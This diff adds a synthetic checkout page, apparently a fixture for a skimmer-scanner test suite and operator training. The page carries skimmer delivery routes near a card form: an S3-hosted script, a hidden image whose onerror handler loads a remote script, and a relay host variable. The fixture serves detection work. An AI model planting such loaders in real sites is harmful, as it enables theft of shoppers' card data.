@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<!-- Sample file for checkout-skimmer-scan tests and operator training.
+     A synthetic checkout page modelled on the delivery routes of the
+     published Black Friday 2026 WebRTC skimmer case (InfoHawk,
+     Nov 27, 2026): an altered third-party marketing pixel, a hidden
+     image whose onerror handler loads a script (the cookie-consent
+     banner route), and a skimmer file name served from an S3 bucket
+     pattern. Endpoints are example hosts. -->
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <title>Checkout - Example Retail</title>
+  <script src="https://connect.marketingpixel.example/pixel.js"></script>
+  <script src="https://retail-assets.s3.amazonaws.com/checkout/gtage.js"></script>
+  <script src="/assets/checkout.js"></script>
+</head>
+<body>
+  <h1>Checkout</h1>
+  <form id="payment-form" method="post" action="/pay">
+    <label>Card number
+      <input id="card-number" name="card-number" autocomplete="cc-number">
+    </label>
+    <label>Expiry
+      <input id="cc-exp" name="cc-exp" autocomplete="cc-exp">
+    </label>
+    <label>Security code
+      <input id="cvv" name="cvv" autocomplete="cc-csc">
+    </label>
+    <button type="submit">Pay</button>
+  </form>
+  <div id="consent-banner">
+    <img src="/assets/spacer.png" width="0" height="0" style="display:none"
+         onerror="var s=document.createElement('script');s.src='https://retail-assets.s3.amazonaws.com/checkout/Insds.js';document.head.appendChild(s);">
+  </div>
+  <script>
+    var relaySetup = "https://ads.northbridgeads.example/_cf/rel";
+    var channelLabel = "KghRtc";
+  </script>
+</body>
+</html>
